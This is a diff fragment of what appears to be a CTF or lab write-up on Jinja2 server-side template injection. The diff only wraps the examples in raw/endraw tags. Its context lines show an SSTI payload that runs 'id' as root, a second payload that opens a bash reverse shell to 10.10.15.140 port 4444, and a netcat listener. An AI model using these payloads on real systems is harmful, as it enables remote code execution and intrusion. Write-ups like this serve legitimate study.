@@ -69,6 +69,7 @@ Response renders `49` in place of the name field — Jinja2 expression evaluated
 
 **RCE confirmation:**
 
+{% raw %}
 ```
 {{ self._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read() }}
 → uid=0(root) gid=0(root) groups=0(root)
@@ -85,6 +86,7 @@ The internal application runs as `root` inside a Docker container. Reading the u
 ```
 {{config.__class__.__init__.__globals__['os'].popen("bash -c 'bash -i >& /dev/tcp/10.10.15.140/4444 0>&1'").read()}}
 ```
+{% endraw %}
 
 ```bash
 nc -lnvp 4444
